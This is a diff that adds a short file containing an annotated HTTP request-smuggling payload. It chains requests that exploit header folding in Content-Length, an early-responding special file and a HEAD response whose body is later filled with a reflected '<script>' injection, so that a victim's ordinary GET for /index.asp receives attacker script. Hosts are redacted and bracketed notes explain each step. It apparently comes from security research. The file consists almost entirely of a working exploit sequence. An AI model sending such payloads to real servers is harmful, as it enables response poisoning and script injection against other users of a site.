@@ -1,0 +1,20 @@
+{[!!!attacker!!!]POST /null HTTP/1.1[!!!special file - respond early!!!]
+Host: <redacted>
+Content-length:
+ 42[!!!visible - understands header folding!!!]
+
+[!!!early response 1 here!!!][!!!interpret 42 bytes as ignored req body!!!]GET /aa HTTP/1.1
+Content-Length: 82
+X: y}{[!!!attacker!!!]Get/bb HTTP/1.1
+Host: <redacted>
+????: ??????[!!!injected headers absorbed in dummy request!!!]
+
+}[!!!response 2 here - not used for anything!!!]{[!!!attacker!!!]HEAD /index.asp HTTP/1.1
+Host: <redacted>
+
+}[!!!resp 3 created here with type html, but waiting for content!!!]{[!!!attacker!!!]GET /?<script>alert(1 HTTP/1.1
+X: y[!!!victim!!!]GET /index.asp HTTP/1.1
+Host: <redacted>
+????: ??????
+
+}[!!!resp 4 containing reflected attacker <script>... appended to resp 3 body!!!][!!!response 3 here!!!]{
